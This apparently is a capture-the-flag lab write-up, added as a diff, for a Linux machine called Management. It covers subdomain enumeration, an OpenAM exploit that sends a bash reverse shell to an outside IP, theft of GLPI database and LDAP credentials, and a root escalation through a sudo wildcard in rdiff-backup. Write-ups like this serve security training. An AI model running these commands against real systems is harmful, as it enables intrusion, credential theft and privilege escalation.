@@ -1,0 +1,74 @@
+# Profile
+- Lab: Management
+- ip: 10.129.133.178
+- Category: Linux
+
+# Enumeration
+sudo nmap -sC -sV -p- 10.129.133.178 -oN mg_nmap
+
+10.129.133.178 --> https://management.htb --> https://sso.management.htb --> https://sso.management.htb/openam/XUI/#login/
+
+( ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt -u https://management.htb -H "Host: FUZZ.management.htb" -mc all -fs 178 --> sso )
+
+# Exploitation
+
+- OpenAM
+  https://sso.management.htb/openam/XUI/#login/
+  Content-API-Version: resource=2.1 --> might be the same version as OpenAM or an indice to get its version
+  \---> CVE-2026-33439
+
+  └──╼ $./CVE-2026-33439.py --url https://sso.management.htb/openam --command 'bash -i >& /dev/tcp/10.10.17.103/7777 0>&1'
+  
+  nc -lvpn 7777
+
+  **And we get a shell as openam ( foothold ).**
+  
+  ## As openam
+  We got the shell, we look around a bit.
+  cat /etc/passwd --> Tells us we have Owen Castellan and root which are interesting for us.
+  
+```lin
+^[[1;34m^[[1;95mopenam^[[0m^[[0m      1697  9.4 27.1 4011612 1090668 ?     Ssl  11:13   5:45 /usr/lib/jvm/^[[1;32mjava^[[0m-21-openjdk-amd64/bin/java -Djava.util.logging.config.file=^[[1;31m/opt/openam-tomcat/conf^[[0m/logging.properties -Djava.util.logging.manager=org.apache.juli.ClassLoaderLogManager -Djdk.tls.ephemeralDHKeySize=2048 -Djava.protocol.handler.pkgs=org.apache.catalina.webresources -Dsun.io.useCanonCaches=false -Dorg.apache.catalina.security.SecurityListener.UMASK=0027 --add-opens=java.base/java.lang=ALL-UNNAMED --add-opens=java.base/java.lang.reflect=ALL-UNNAMED --add-opens=java.base/java.io=ALL-UNNAMED --add-opens=java.base/java.util=ALL-UNNAMED --add-opens=java.base/java.util.concurrent=ALL-UNNAMED --add-opens=java.rmi/sun.rmi.transport=ALL-UNNAMED -server -Xms512m -Xmx1024m -Dcom.iplanet.services.configpath=^[[1;31m/opt/openam/config^[[0m -Dcom.sun.identity.configuration.directory=^[[1;31m/opt/openam/config^[[0m -Dfile.encoding=UTF-8 -classpath ^[[1;31m/opt/openam-tomcat/bin^[[0m/bootstrap.jar:^[[1;31m/opt/openam-tomcat/bin^[[0m/tomcat-juli.jar -Dcatalina.base=^[[1;31m/opt/openam-tomcat^[[0m -Dcatalina.home=^[[1;31m/opt/openam-tomcat^[[0m -Djava.io.tmpdir=^[[1;31m/opt/openam-tomcat/temp^[[0m org.apache.catalina.startup.Bootstrap start
+
+
+```
+  Using the result of linpeas.sh, we find interesting credentials at /opt/glpi/config/config_db.php, let's look further into it.
+  ```/opt/glpi/config/config_db.php
+  <?php
+class DB extends DBmysql {
+   public $dbhost = '127.0.0.1';
+   public $dbuser = 'glpi';
+   public $dbpassword = '8rhu0L6Pw4Y7';
+   public $dbdefault = 'glpidb';
+   public $use_utf8mb4 = true;
+   public $allow_datetime = false;
+   public $allow_signed_keys = false;
+}
+```
+  
+  Then `mysql -u glpi -p'8rhu0L6Pw4Y7' glpidb` --> `select rootdn,rootdn_passwd from glpi_authldaps;` and we get this password avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw== 
+  Decrypt the password with the glpi key
+  ```cd /opt/glpi
+php -r 'define("GLPI_CONFIG_DIR","/opt/glpi/config"); require "vendor/autoload.php"; echo (new \GLPIKey())->decrypt("avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==") . "\n";'
+  ```
+  And we recovered the following password WpczC40GhTbk which seems to be owen's password.
+
+  ## As owen
+  ```
+  sudo -l
+Matching Defaults entries for owen on management:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin,
+    use_pty
+
+User owen may run the following commands on management:
+    (root) NOPASSWD: /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only *
+  ```
+  Bypass to root by exploiting the * at the end to add more arguments.      
+  rdiff-backup --remote-schema "sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path %s" /root::/root /tmp/root_backup
+  
+  And now that we have the all /root files, we can get all sensitive files ( ssh private key to access later, root flag ) easily, in fact we have root privileges.
+# Links
+https://github.com/OpenIdentityPlatform/OpenAM/security/advisories/GHSA-wg5r-wc3x-39vc
+https://www.sentinelone.com/vulnerability-database/cve-2026-62379/#cq=i1
+https://github.com/rh33t/CVE-2026-33439-Poc/blob/main/CVE-2026-33439.py // this one
+https://nvd.nist.gov/vuln/detail/cve-2026-33439
